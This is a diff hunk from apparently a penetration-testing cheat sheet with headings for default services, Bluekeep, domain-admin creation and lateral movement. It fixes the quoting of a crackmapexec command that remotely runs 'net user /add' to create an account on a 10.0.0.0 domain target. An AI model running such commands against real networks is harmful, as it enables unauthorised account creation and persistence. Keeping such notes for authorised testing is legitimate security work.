@@ -27,7 +27,7 @@ Default FTP , SSH, Telnet
 Bluekeep  
 
 **creating domain admin**  
-crackmapexec -d '' -u '' -p '' -X "net user /add username2019 'passwordsandthings' /domain 10.0.0.0  
+crackmapexec -d '' -u '' -p '' -X "net user /add username2019 'passwordsandthings'" /domain 10.0.0.0  
 
 **lateral movements**  
 DCOM  
